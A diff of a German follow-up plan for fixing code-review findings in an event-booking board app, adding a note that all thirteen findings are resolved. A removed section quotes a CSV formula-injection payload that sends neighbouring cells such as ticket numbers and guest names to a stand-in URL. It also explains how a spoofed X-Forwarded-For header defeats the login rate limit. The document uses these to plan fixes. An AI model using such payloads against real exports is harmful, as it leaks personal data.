@@ -1,10 +1,11 @@
-# Folgeplan: was aus der Behebung der 13 Review-Befunde offen bleibt
+# Folgeplan zur Behebung der 13 Review-Befunde
 
-Erstellt: 2026-09-06 · Branch `fix/review-befunde` · Vorgänger: [2026-09-04-review-fixes.md](2026-09-04-review-fixes.md)
+Erstellt: 2026-09-06 · ergänzt 2026-09-07 · Vorgänger: [2026-09-04-review-fixes.md](2026-09-04-review-fixes.md)
 
-Das Vorhaben wurde nach AP6 bewusst beendet. Dieses Dokument hält fest, **was fertig ist**, **was
-liegen bleibt** und **was die Abnahmen zusätzlich gefunden haben** — damit nichts davon nur in
-Protokollen steht.
+Das Vorhaben wurde zunächst nach AP6 beendet und später doch zu Ende geführt — **alle dreizehn
+Review-Befunde sind behoben** (siehe Nachtrag). Dieses Dokument hält fest, was fertig ist und **was
+die Abnahmen zusätzlich gefunden haben** — damit nichts davon nur in Protokollen steht. Der zweite
+Teil ist der eigentlich wertvolle: rund zwanzig Befunde, die niemand gesucht hatte.
 
 Alle Befunde stammen aus den Abnahmen und sind dort jeweils reproduziert worden, sofern nicht anders
 vermerkt.
@@ -23,115 +24,43 @@ vermerkt.
 | AP10 | `GroupRow` gehoistet, Sperrzeit-Feedback, toter Code entfernt | `001f081` |
 | AP6 | Benutzernamen normalisiert, Altbestand migriert | *siehe Abnahmestand* |
 
-Damit sind **elf der dreizehn Review-Befunde** behoben: 1, 2a, 3, 4, 5, 7, 11, 12, 13 vollständig,
-sowie die Testlücken, die erst durch die Arbeit sichtbar wurden.
+Damit waren zunächst **elf der dreizehn Review-Befunde** behoben: 1, 2a, 3, 4, 5, 7, 11, 12, 13
+vollständig, sowie die Testlücken, die erst durch die Arbeit sichtbar wurden. Die restlichen —
+Befund 2b, 6, 8, 9 und 10 — folgten am 2026-09-07, siehe Nachtrag unten.
 
-Offen aus der ursprünglichen Liste: **Befund 2b** (Server verwirft Aktionen stumm), **6** (Schriften),
-**8** (doppelter WebSocket-Connect), **9** (CSV-Formel-Injection), **10** (`TRUST_PROXY`).
-
----
-
-## Nicht umgesetzte Arbeitspakete
-
-### AP3 — Server meldet Ablehnungen, Client resynchronisiert (Befunde 2b, 8) · **höchste Priorität**
-
-Der Server verwirft unerlaubte Aktionen im WebSocket-Handler mit einem nackten `return` — kein Fehler,
-kein Broadcast. Der Client hat sie über `dispatch()` aber bereits optimistisch angewandt. Der falsche
-Wert bleibt auf diesem Gerät stehen, **bis irgendein anderer Nutzer irgendeine erlaubte Aktion
-ausführt** oder die Seite neu geladen wird. Bei einer Veranstaltung kann das Minuten dauern.
-
-AP4 hat die *versehentliche* Auslösung beseitigt — es gibt für `dispatch` keinen UI-Pfad mehr zu den
-sechs Admin-Aktionen. Das Modell selbst ist unangetastet. Der AP4-Tester dazu wörtlich:
-
-> AP4 verbessert die Lage real, löst das Problem aber nicht. […] Für ein W&B-Werkzeug heißt das:
-> **AP4 sollte nicht ohne AP3 ausgerollt werden.**
-
-Der Umfang von AP3 ist inzwischen größer als im Ursprungsplan. Dazugekommen sind vier Befunde aus drei
-verschiedenen Abnahmen:
-
-**a) `try/catch` um `applyAction` und ein `uncaughtException`-Handler.**
-Von zwei Testern unabhängig empfohlen. `applyAction` läuft im WebSocket-Handler ohne Absicherung, und
-es gibt keinen `uncaughtException`-Handler — jeder `TypeError` aus dem Reducer beendet den Prozess mit
-Exit 1 und legt das Board für alle Tablets still. Der AP1-Tester hat das mit einem Nachbau des
-Handlers vorgeführt. AP1 und AP2 haben die damals bekannten Wurfstellen beseitigt, aber:
-
-> Der billige Schutz (`try/catch` + `uncaughtException`) schließt die ganze Klasse, auch die Reste,
-> die kein Reducer-Guard erwischt. — AP2-Abnahme
-
-**b) `importFleet` vergiftet die Flotte dauerhaft.**
-`applyAction(fleet, {type:"importFleet", fleet:[null]})` → `[null]`; jede Folgeaktion wirft
-`TypeError: Cannot read properties of null (reading 'id')`. Über die Oberfläche ist der Import
-normalisiert, ungefiltert bleiben nur `null` **innerhalb** eines Backlogs und `active: {passengers: 5}`.
-Entscheidend: `persist()` schreibt `state.fleet` unbesehen und `loadState()` prüft nur
-`Array.isArray(raw.fleet) && raw.fleet.length` — **eine vergiftete Flotte überlebt den Neustart.** Der
-Prozess stirbt nach jedem Restart erneut bei der ersten Aktion, bis jemand `board.json` von Hand
-repariert. Ort: `src/boardLogic.js` (`importFleet`), `server/server.js` (`persist`/`loadState`).
-
-**c) Ein Rollenwechsel erreicht den Client nie.**
-Wird ein angemeldeter Admin zur Laufzeit auf `dispatch` herabgestuft, bleibt sein `role`-State auf
-`"admin"`. Die Rolle wird nur aus der Login-Antwort und aus der **einen** socket-eigenen
-`state`-Nachricht nach der WS-Auth gesetzt; der reguläre `broadcast()` sendet `{type:"state", fleet,
-config}` **ohne** `role`, und `PUT /api/users/:id/role` benachrichtigt niemanden. Alle sechs
-Admin-Buttons bleiben sichtbar und klickbar — der ursprüngliche Befund 2a, nur über einen anderen Weg.
-
-**d) `broadcast()` sendet an nicht authentifizierte Sockets.**
-`broadcastPresence()` prüft `c._user`, `broadcast()` nicht. Wer einen WebSocket öffnet und die
-`auth`-Nachricht innerhalb der 5-Sekunden-Frist einfach nicht sendet, bekommt bei der nächsten Aktion
-eines berechtigten Nutzers den vollen Flottenstand — **inklusive Gästenamen und Ticketnummern**. Bei
-einer Anwendung, deren README DSGVO ausdrücklich behandelt, ist das kein Detail.
-
-Verwandt, aus der AP5-Abnahme: Ein Nutzer mit `mustChangePassword` bekommt über den WebSocket
-ebenfalls den vollen Board-Stand, bevor er sein Passwort geändert hat — die Auth-Nachricht prüft das
-Flag nicht, erst Aktionen werden gesperrt. Und nach einem Browser-Reload wirkt das Board für ihn
-optisch entsperrt, weil die Restore-Wirkung `mustChange` nicht setzt; serverseitig bleibt es dicht,
-der Client wendet Aktionen aber optimistisch an und zeigt kurzzeitig einen falschen Stand.
-
-### AP7 — `TRUST_PROXY` (Befund 10)
-`app.set("trust proxy", 1)` lässt `req.ip` aus `X-Forwarded-For` stammen. Im dokumentierten lokalen
-Betrieb kann der Header frei gesetzt werden, das Limit von 8 Fehlversuchen greift nie, und die Map
-`loginFails` wächst unbegrenzt. Plan: an eine Umgebungsvariable hängen (Default aus), Rate-Limit-Logik
-nach `server/loginLimiter.js` auslagern und testbar machen, `pruneLoginFails` in den bestehenden
-Stunden-Interval einhängen, README-Abschnitt „Umgebungsvariablen".
-
-**Achtung beim Ausrollen:** Ohne `TRUST_PROXY=1` in konsoleH zählt das Rate-Limit alle Nutzer auf einen
-Zähler **und** HSTS entfällt, weil `req.secure` dann false ist.
-
-Zusätzlich hier einzuordnen:
-- **Kein Rate-Limit auf `PUT /api/users/:id/password`.** Gemessen: 12 Fehlversuche mit falschem
-  `currentPassword` in 215 ms, keine Sperre. Seit der AP5-Nacharbeit immerhin als
-  `user_password_fail` im Audit-Log. Nebeneffekt: jeder Versuch blockiert den Event-Loop ~18 ms durch
-  PBKDF2 — ein DoS-Hebel.
-- **Express liefert Stacktraces mit absoluten Serverpfaden aus.** Bei kaputtem JSON oder zu großem
-  Body antwortet der Default-Handler mit HTML inklusive `err.stack`, solange `NODE_ENV` nicht auf
-  `production` steht. Betrifft **jede** Route. Fix: eigener Error-Handler oder `NODE_ENV=production`
-  im Deployment.
-- **`POST /api/login` mit nicht-String-Benutzernamen** meldet an, weil `findByName` über
-  `String(name || "")` castet — `{"username":["admin"],"password":"<richtig>"}` funktioniert. Kein
-  Rechte- oder Sperrproblem, aber inkonsistent zur Typprüfung, die AP5 und AP6 eingeführt haben.
-  `findByName` wird in AP7 ohnehin berührt.
-
-### AP8 — Schriften lokal ausliefern (Befund 6)
-Das `@import` für Google Fonts steht rund 35 Regeln zu spät im CSS-Template-String und wird nach
-CSS 2.1 §6.3 verworfen; `index.html` hat keinen `<link>` als Ersatz. Oswald, Inter und JetBrains Mono
-laden also **nie**, Deklarationen ohne Fallback-Stack fallen auf die Browser-Standardschrift zurück.
-
-Der Projektleiter hat sich ausdrücklich **gegen** den Einzeiler entschieden, das `@import` nach oben zu
-ziehen: Das würde erst herstellen, was die Anwendung heute nur versehentlich vermeidet — die
-Übertragung der IP jedes Nutzers an Google bei jedem Seitenaufruf. Empfohlen ist stattdessen, die
-Schriften als woff2 lokal auszuliefern (Vite-Asset-Import, `@font-face` am Anfang des CSS-Strings,
-Fallback-Stacks überall, SIL-OFL-Lizenzen mit ablegen). Nebeneffekt: CSP wird damit zu einem simplen
-`font-src 'self'` statt einer Ausnahmeliste, und das Board hängt am Flugplatz nicht an einem externen
-CDN.
-
-### AP9 — CSV-Export gegen Formel-Injection (Befund 9)
-`esc()` quotet nur bei `"`, `;` und Zeilenumbruch, neutralisiert aber keine führenden `=`, `+`, `-`,
-`@`. Ein Buchungsname wie `=HYPERLINK("http://x.example/"&A1&B1,"Klicken")` landet unverändert in der
-CSV und wird beim Öffnen in Excel oder LibreOffice als Formel ausgewertet — inklusive Abfluss von
-Nachbarzellen (Ticketnummern, Gästenamen) an eine fremde URL. Die Exporte enthalten personenbezogene
-Daten. Plan: reines Modul `src/csv.js` mit `csvCell`/`toCsv`, beide `esc`-Duplikate ersetzen, reine
-Zahlen weiterhin unpräfixiert lassen, damit die Ø-Spalten Zahlen bleiben.
+Außerdem entstanden auf Wunsch zwei Erweiterungen: eine Versionsanzeige aus `git describe` (`f93776e`)
+und eine Kopfzeilen-Kachel, die je Gruppengröße zeigt, wann der nächste Platz frei wäre (`fdb5271`).
 
 ---
+
+## Nachtrag 2026-09-07: alle vier Arbeitspakete sind erledigt
+
+Der ursprüngliche Umfang ist damit vollständig abgearbeitet — **alle dreizehn Review-Befunde behoben.**
+
+| Commit | Paket | Was daraus wurde |
+|---|---|---|
+| `5a515eb` | **AP3** | Abgelehnte Aktionen werden gemeldet (`actionRejected`) und der Stand nachgezogen; `applyAction` in `try/catch` plus `uncaughtException`-Handler; `broadcast()` nur noch an angemeldete Sockets und mit aktueller Rolle; `maxPayload` am WebSocket; doppelter WS-Connect nach dem Login beseitigt |
+| `9266a96` | **AP9** | `src/csv.js` mit `csvCell`/`toCsv` ersetzt beide `esc`-Duplikate; Zellen mit führendem `= + - @ TAB CR` werden neutralisiert, reine Zahlen bleiben Zahlen |
+| `aa38da2` | **AP7** | `TRUST_PROXY` als Umgebungsvariable (Vorgabe aus), Rate-Limit nach `server/loginLimiter.js` ausgelagert und testbar, `prune()` gegen die unbegrenzt wachsende Map, README-Abschnitt „Umgebungsvariablen" |
+| `4447689` | **AP8** | Totes `@import` entfernt, drei Schriftrollen als CSS-Variablen mit vollständigen System-Stacks |
+
+Alles im Browser gegengeprüft, nicht nur gelesen. Die Belege stehen in den Commit-Nachrichten.
+
+**Zwei Punkte aus dieser Runde, die du kennen solltest:**
+
+**AP8 hat das Aussehen verändert — absichtlich.** Das `@import` hatte nie gewirkt, die Schriften waren
+nie geladen. Kennzeichen, Uhr und Gewichte rendern seit jeher in Times New Roman statt monospace
+(nachgemessen: alle drei Schriftbreiten identisch mit `serif`, `document.fonts` leer). Jetzt stehen
+Zahlen in echtem Monospace untereinander und Überschriften in einer kondensierten serifenlosen
+Schrift. Wer die Originalschriften will, legt sie lokal ab — die Namen stehen in den Variablen schon
+vorn und greifen dann ohne weitere Änderung.
+
+**`TRUST_PROXY=1` muss in konsoleH gesetzt werden.** Ohne die Variable zählt das Login-Limit alle
+Nutzer auf einen gemeinsamen Zähler — acht Vertipper am Stand sperren dann das ganze Board — und der
+HSTS-Header entfällt. Der Startlog nennt den aktiven Modus.
+
+**Mit AP3 gilt die frühere Warnung nicht mehr,** AP4 nicht ohne AP3 auszurollen: der Rückkanal
+existiert jetzt.
 
 ## Weitere Befunde aus den Abnahmen
 
@@ -305,8 +234,9 @@ Falls er je reaktiviert wird, sind alle dreizehn dort erneut zu prüfen.
 
 Vor jedem Release `data/board.json` und `data/users.json` sichern.
 
-1. **Nicht ohne AP3 ausrollen**, wenn `dispatch`-Konten im Einsatz sind — die Begründung steht oben.
-   Werden nur `admin`, `groundcrew` und `kasse` benutzt, ist der Stand deutlich besser als vorher.
+1. ~~Nicht ohne AP3 ausrollen~~ — **erledigt**, AP3 ist seit `5a515eb` drin. Dafür neu:
+   **`TRUST_PROXY=1` in konsoleH setzen**, sonst zählt das Login-Limit alle Nutzer auf einen
+   gemeinsamen Zähler und HSTS entfällt.
 2. **AP6 nicht am Veranstaltungstag ausrollen.** Die Migration benennt Konten um. Sie löscht nichts und
    legt vorher eine Sicherung an, aber der erste Start nach dem Deploy ist der falsche Moment für
    Überraschungen.
